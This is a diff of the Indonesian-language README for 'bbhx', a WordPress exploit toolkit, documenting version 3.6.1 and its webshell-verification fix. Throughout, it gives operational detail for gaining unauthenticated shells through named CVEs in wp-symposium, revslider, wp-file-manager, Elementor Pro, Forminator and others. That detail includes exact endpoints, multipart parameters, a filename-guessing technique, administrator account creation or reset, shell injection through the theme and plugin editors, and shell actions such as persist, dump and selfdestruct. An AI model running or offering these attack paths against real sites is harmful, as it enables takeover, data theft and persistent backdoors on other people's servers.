@@ -1,6 +1,6 @@
 # bbhx — WordPress Exploit Toolkit
 
-**Versi:** `3.6.0`
+**Versi:** `3.6.1`
 **Bahasa:** PHP 8.1+ (CLI, multi-file: `bbhx.php` + `lib/*.php`)
 **Dites di:** Windows + PHP 8.2.12, WordPress 7.0.1 (wp2shell, MySQL/MariaDB) & WordPress 7.2 (lab plugin, SQLite); Linux WSL Ubuntu 24.04 + PHP 8.3.6, WordPress 7.2 SQLite (locateandfilter, ics-calendar, tema NasaTheme mock)
 **Metode:** recon → cari vuln → unauth / brute / login → **dapetin webshell PHP** → eksekusi command / panel web
@@ -23,7 +23,17 @@ Yang diambil dari pendekatan `php2shell` cuma **metodenya** — pola umum recon 
 
 ## Versi
 
-### v3.6.0 (rilis terakhir) — lane tema: Flozen / Zella (NasaTheme) unauth font ZIP upload → shell
+### v3.6.1 (rilis terakhir) — fix false-positive verify shell (soft-404 "Halaman ini tidak ada") + kandidat cwd wp-symposium
+
+- **Gejala**: `wp-symposium` (dan modul lain) dilaporin `ACCESS GRANTED` padahal waktu URL shell dibuka di browser yang muncul halaman **"Halaman ini tidak ada / Alamatnya mungkin salah ketik atau halamannya sudah dipindah. Mulai lagi dari sini:"** (halaman 404/soft-404 host).
+- **Akar masalah**: `verify_shell()` lama cuma ngecek body respons mengandung string `BBHX_OK` dari request `GET <shell>?bbhx=echo+BBHX_OK`. Host soft-404 (balas HTTP 200 + halaman error yang mantulin URL asli, mis. di `<link rel="canonical">` / teks URL) jadi ikut memuat `BBHX_OK` → false positive; shell-nya sendiri gak pernah ada.
+- **Fix verifikasi** (`lib/core.php`): `verify_shell()` sekarang pakai `verify_shell_probe()` — aksi `?bbhx=php&c=<base64>` yang `echo` **token acak** `BBHX_OK_<hex>` (token cuma ada di body kode base64, **gak pernah muncul di URL**), respons harus HTTP 200 + token. Fallback shell lama (v1–v3, `echo BBHX_OK` mentah) lewat `verify_shell_body_ok()`: body wajib output polos (`BBHX_OK`, tanpa HTML/`<`/`bbhx=`), jadi halaman 404 yang mantulin query ditolak. Dipakai semua modul (lewat `verify_shell()`) + probe paralel `mod-pe` (`pe_probe_seq`, token acak) + `mod-gravityforms` (probe token acak).
+- **wp-symposium** (`lib/mod-basic.php`): kandidat URL shell diperluas lewat `wps_candidates()` — `uploader_dir=./<rand>/` relatif ikut cwd PHP, jadi selain folder script & root WP, dicoba juga root host + ancestor base (WP di subdir `/blog` dengan cwd `public_html`), `wp-admin/`, `wp-content/`, `plugins/`, folder plugin, `server/`, `uploads/`, plus field `url` dari response JSON handler; duplikat dibuang. Error dari handler (`files[0].error`) dicatat di `--debug`.
+- **Selftest** 52 cek hijau (+2: `verify shell anti false-positive` — token gak ada di URL, body 404 yang mantulin `?bbhx=echo BBHX_OK` ditolak; `wp-symposium kandidat cwd` — WP root & subdir).
+- **Tes lab Linux** (WSL, WP 7.2 SQLite, `php -S 127.0.0.1:8092` + router soft-404 HTTP 200 yang mantulin URL, wp-symposium 14.11 asli, `index.php` di-`chdir()` ke induk WP buat simulasi cwd = folder induk): logika lama → `code=200 hasBBHX_OK=YES-FALSE-POSITIVE`; `verify_shell` baru ke URL yang gak ada → `false`; `try_wpsymposium` → `http://127.0.0.1:8092/bbhxff7f6aa4e5/bbhx.php` (di root host, bukan folder script), `verify_shell` OK, `?bbhx=echo BBHX_LIVE` → `BBHX_LIVE`; plugin gak ada di host soft-404 → `NULL` (bukan false positive). Lab dibersihin.
+- **Catatan**: kalau URL shell yang bener dibuka di browser tanpa parameter, shell v4 balas body kosong (bukan halaman 404). Kalau muncul halaman "Halaman ini tidak ada…", berarti yang kebuka halaman 404 host — pakai URL yang dikasih baris `shell:`/`pakai:` (`<url>?bbhx=echo+id` atau `panel`).
+
+### v3.6.0 — lane tema: Flozen / Zella (NasaTheme) unauth font ZIP upload → shell
 
 - **Modul baru `lib/mod-nasa-fonts.php`** (prefix `nasa_font_*` + `try_nasa_fonts()`) — dua tema premium NasaTheme yang pakai handler AJAX sama:
   - **Flozen (`flozen-theme`) ≤ 1.5.0** — CVE-2025-49071 (fixed 1.5.1), fungsi `flozen_add_new_custom_font()`.
@@ -584,14 +594,14 @@ php bbhx.php selftest
       - **Plugin zip upload** — zip plugin `bbhxshell` lewat `plugin-install.php?tab=upload` → `update.php?action=upload-plugin` → shell di `wp-content/plugins/bbhxshell/bbhxshell.php`.
       - **Theme editor** — `theme-editor.php`: inject snippet shell setelah `<?php`. **Tema non-aktif dicoba dulu** (lebih aman + gak kena loopback check WP).
       - **Plugin editor** — `plugin-editor.php`: sama, inject snippet ke file plugin utama. **Plugin non-aktif dulu** (urut dari halaman editor paling kecil; file > 700 KB di-skip), baru plugin aktif.
-   5. Tiap kandidat diverifikasi: `GET <shell>?bbhx=echo+BBHX_OK`.
+   5. Tiap kandidat diverifikasi `verify_shell()`: aksi `?bbhx=php&c=<base64>` yang `echo` token acak `BBHX_OK_<hex>` (token gak ada di URL, jadi halaman 404/soft-404 yang mantulin query gak lolos); fallback shell lama: `GET <shell>?bbhx=echo+BBHX_OK` dengan body polos.
 5. **Eksekusi** — `cmd` manggil `<shell>?bbhx=<urlencoded command>` (+ `&cwd=` kalau `--cwd`), output dikembalikan apa adanya lalu di-`rtrim`. Shell v3 nambah aksi bawaan (`panel` ber-kunci `k`, `info`, `ls`, `read`, `write`, `upload`, `download`, `rm`, `mkdir`, `rename`, `chmod`, `find`, `sql`, `dump`, `wpadmin`, `wpplugins`, `wpcli`, `php`, `persist`, `selfdestruct`, `cmd`) yang dipanggil CLI lewat `shell_url_action()`; state nyimpen `shell.key` + `shell.sv` buat panel/upgrade.
 
 ---
 
 ## Modul unauth (tanpa kredensial)
 
-Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **sebelum** jalur login. Jadi `shell` / `exploit` / `cmd` tanpa `-U/-P` bisa dapet shell kalau pluginnya ada. Tiap kandidat shell diverifikasi `?bbhx=echo BBHX_OK`. Pengecualian: **wp2shell** (core), `acf-extended`, dan `the-events-calendar` gak upload shell langsung — semuanya **bikin/reset akun administrator** dulu (auth bypass), lalu akun itu dipakai di tahap login + pasang shell.
+Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **sebelum** jalur login. Jadi `shell` / `exploit` / `cmd` tanpa `-U/-P` bisa dapet shell kalau pluginnya ada. Tiap kandidat shell diverifikasi `verify_shell()` (aksi `php` + token acak yang gak ada di URL; lihat v3.6.1 — soft-404 host gak bikin false positive lagi). Pengecualian: **wp2shell** (core), `acf-extended`, dan `the-events-calendar` gak upload shell langsung — semuanya **bikin/reset akun administrator** dulu (auth bypass), lalu akun itu dipakai di tahap login + pasang shell.
 
 | Plugin / target | Rentan | CVE | Endpoint | Shell mendarat di |
 |---|---|---|---|---|
@@ -599,7 +609,7 @@ Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **s
 | `wp-file-manager` | ≤ 6.8 | CVE-2020-25213 | `wp-content/plugins/wp-file-manager/lib/php/connector.minimal.php` (elFinder `cmd=open` → `cmd=upload`) | `wp-content/plugins/wp-file-manager/lib/files/<shell>` |
 | `simple-file-list` | ≤ 4.2.2 | CVE-2020-36847 | `wp-content/plugins/simple-file-list/ee-upload-engine.php` (upload `.png`) → `ee-file-engine.php` (rename ke `.php`) | `wp-content/uploads/simple-file-list/<nama-random>.php` |
 | `revslider` | ≤ 3.0.95 | CVE-2014-9735 | `wp-admin/admin-ajax.php` → `action=revslider_ajax_action`, `client_action=update_plugin`, `update_file=@zip` | `wp-content/plugins/revslider/temp/update_extract/revslider/<shell>` |
-| `wp-symposium` | ≤ 14.11 | CVE-2014-10021 | `wp-content/plugins/wp-symposium/server/php/index.php` (atau `mobile-files/server/php/index.php`) multipart `uploader_uid`, `uploader_dir`, `uploader_url`, `files[]` | `wp-content/plugins/wp-symposium/server/php/<rand>/<shell>` atau `/<rand>/<shell>` |
+| `wp-symposium` | ≤ 14.11 | CVE-2014-10021 | `wp-content/plugins/wp-symposium/server/php/index.php` (atau `mobile-files/server/php/index.php`) multipart `uploader_uid`, `uploader_dir`, `uploader_url`, `files[]` | `wp-content/plugins/wp-symposium/server/php/<rand>/<shell>` (cwd = folder script) atau `/<rand>/<shell>` (cwd = docroot / folder induk WP; lihat `wps_candidates()`) |
 | `pro-elements` | ≤ 4.2.1 | CVE-2026-32475 | `wp-admin/admin-ajax.php` → `action=elementor_pro_forms_send_form` + multipart `form_fields[<field>][0]` (file kosong) & `[1]` (payload) | `wp-content/uploads/elementor/forms/<uniqid>.php` |
 | `elementor-pro` | ≤ 4.2.1 | CVE-2026-32475 | sama kayak `pro-elements` (plugin Elementor Pro asli) | `wp-content/uploads/elementor/forms/<uniqid>.php` |
 | `forminator` | ≤ 1.56.1 | CVE-2026-15748 | `wp-admin/admin-ajax.php` → `action=forminator_submit_form_custom-forms`, forged record di field Select (`return=1`, `field_type=upload`, `field_array[additional-type]=ph(p)|text/x-php`) + upload payload | `wp-content/uploads/forminator/<form_id>_<wp_hash>/uploads/<random12>-<shell>.php` (URL dicari via REST media) |
@@ -619,7 +629,7 @@ Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **s
 - **wp-file-manager (CVE-2020-25213)** — root volume elFinder = `lib/files/` (bukan `uploads/`). Versi 8.x udah ditutup: `connector.minimal.php` 404, upload cuma lewat `admin-ajax` + nonce + `manage_options`.
 - **simple-file-list (CVE-2020-36847)** — butuh plugin **aktif** dan folder `wp-content/uploads/simple-file-list/` udah ada (dibuat plugin saat shortcode/list-nya dibuka). Shell diupload sebagai `<name>.png` (lolos whitelist ekstensi) dengan token `md5('unique_salt' . timestamp)`, lalu di-rename lewat `ee-file-engine.php` (`eeFileAction=Rename|<name>.php`) — fungsi rename gak cek ekstensi. Nama file random `bbhx<hex>`. Kalau admin ganti upload dir dari default, modul gagal (path default di-hard-code).
 - **revslider (CVE-2014-9735)** — butuh plugin **aktif** (hook `wp_ajax_nopriv_revslider_ajax_action`). Zip sengaja cuma berisi `revslider/<shell>` (tanpa `revslider.php`) supaya plugin asli gak ketimpa; handler `updatePlugin()` udah terlanjur ekstrak zip ke `temp/update_extract/` sebelum validasi folder, jadi shell tetap mendarat walau respons abis itu error "Wrong update extracted folder". Respons dianggap sukses kalau body memuat `Update in progress`. Versi patched (≥ 3.0.96) → `admin-ajax.php` balas `0` karena hook nopriv udah dicabut.
-- **wp-symposium (CVE-2014-10021)** — plugin **gak harus aktif**; cukup file plugin ada di `wp-content/plugins/wp-symposium/`. Multipart dikirim ke `server/php/index.php` dengan `uploader_dir=./<rand>/` — **wajib folder random baru**, karena `UploadHandler` manggil `recursive_remove_directory($upload_dir)` dan bakal ngapus isi folder kalau lo pakai folder yang udah ada (mis. `./`). `upload_dir` relatif ikut cwd PHP: kalau cwd = folder script (umum di Apache/php-fpm) shell ada di `.../server/php/<rand>/<shell>`; kalau cwd = docroot shell ada di `/<rand>/<shell>`. Tool verifikasi dua-duanya.
+- **wp-symposium (CVE-2014-10021)** — plugin **gak harus aktif**; cukup file plugin ada di `wp-content/plugins/wp-symposium/`. Multipart dikirim ke `server/php/index.php` dengan `uploader_dir=./<rand>/` — **wajib folder random baru**, karena `UploadHandler` manggil `recursive_remove_directory($upload_dir)` dan bakal ngapus isi folder kalau lo pakai folder yang udah ada (mis. `./`). `upload_dir` relatif ikut cwd PHP: kalau cwd = folder script (umum di Apache/php-fpm) shell ada di `.../server/php/<rand>/<shell>`; kalau cwd = docroot shell ada di `/<rand>/<shell>`; kalau cwd = folder induk WP (WP di `/blog`) shell ada di `<origin>/<rand>/<shell>`. Tool verifikasi semua kandidat dari `wps_candidates()` (folder script, root host, ancestor base, `wp-admin/`, `wp-content/`, `plugins/`, folder plugin, `server/`, `uploads/`) + field `url` dari response JSON handler, pakai `verify_shell()` yang baru (token acak, anti soft-404). Catatan: kalau dibuka di browser tanpa query, shell v4 balas body kosong — halaman "Halaman ini tidak ada…" berarti itu halaman 404 host (URL gak ketemu).
 - **pro-elements / elementor-pro (CVE-2026-32475)** — detail paling banyak, baca dulu:
   - **Syarat target**: (1) plugin `pro-elements` / `elementor-pro` **≤ 4.2.1** (patched di 4.2.2: `return` jadi `continue`), (2) ada halaman published yang punya **widget Form** Elementor, (3) field **File Upload** di form itu **non-required** (`required` bikin `validation()` tambah error "No file was uploaded." dan return sebelum payload diproses).
   - **Yang dikirim**: `POST /wp-admin/admin-ajax.php` (tanpa nonce, hook nopriv) dgn `action=elementor_pro_forms_send_form`, `post_id`, `form_id`, `queried_id`, `referrer`, field lain diisi nilai dummy heuristik (email/number/date/dll, field hidden & pilihan ikut bawaan), plus field upload: `[0]` = part dengan `filename=""` (PHP jadiin `UPLOAD_ERR_NO_FILE`, dikirim pakai `CURLStringFile` — butuh PHP 8.1+) dan `[1]` = payload `bbhx.php`.
@@ -628,7 +638,7 @@ Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **s
     - `uniqid()` dipanggil saat `process_field()` → selalu terjadi **sebelum** response diterima client. Jadi probe kandidat nama file dimulai **mundur dari waktu response diterima** (`T1 - 1ms`); kandidat yg ketemu = waktu yg cocok sama `uniqid()`.
     - Biaya = (sisa kerja server setelah `uniqid()` + perjalanan balik network). Di lab: ~8.700 probe ≈ 8 dtk pada ~1.100 req/s. Di target remote lebih lambat (RTT) — makanya ada `--pe-max`, `--pe-conc`, `--pe-time`.
     - Fase cadangan: kalau form punya action lambat setelah upload (mis. email SMTP, bikin `T1` jauh di belakang `uniqid()`), tool juga nyoba sekitar estimasi `T0 + durasi request kalibrasi` (request kalibrasi = payload tanpa file kosong → ditolak "This file type is not allowed." → durasinya dipakai buat estimasi).
-    - Probe di-hit kalau body respons memuat `BBHX_OK` (shell tereksekusi) atau penanda source (`bbhx webshell` → file ada tapi server gak mengeksekusi).
+    - Probe di-hit kalau body respons memuat token acak (aksi `php` + `echo` token, token gak ada di URL) → shell tereksekusi, atau penanda source (`bbhx webshell` → file ada tapi server gak mengeksekusi).
   - **Versi > 4.2.1 (patched)**: modul langsung bilang "sudah ditambal" dan nyaranin kredensial. Kalau dipaksa (`--pe-alt`), tool coba upload biasa pakai ekstensi PHP alternatif `php8`/`php9`/`php10` — cuma lolos kalau admin nyantumin ekstensi itu di `file_types` field; seringnya **ke-upload tapi gak dieksekusi** server sebagai PHP (di `php -S` cuma `.php` yg dieksekusi). Jujur di output, gak dibesarin.
   - **Hasil probe / upload path**: shell selalu mendarat di `wp-content/uploads/elementor/forms/` (dibuat plugin saat upload pertama). Kalau `wp_upload_dir()` site-nya di-alias (mis. `/storage/`), file tetap di path itu; tool pakai URL default `/wp-content/uploads/elementor/forms/`.
   - **Server yang nge-blok `.php` di `wp-content`** (mis. nginx + WordOps deny rule): file shell upload bakal dibalas `403` (bukan dieksekusi) → modul lapor "file ketemu TAPI tidak dieksekusi" atau "nama file tidak ketemu". Itu perilaku server, bukan bug tool.
@@ -856,7 +866,7 @@ Bukan lab — target beneran yang lo punya (nggak diubah apa-apa, cuma baca + su
 
 ```json
 {
-  "tool": { "name": "bbhx", "version": "3.5.0" },
+  "tool": { "name": "bbhx", "version": "3.6.1" },
   "target": "http://127.0.0.1:8080",
   "shell": {
     "url": "http://127.0.0.1:8080/wp-content/uploads/elementor/forms/6b35102e27264.php",
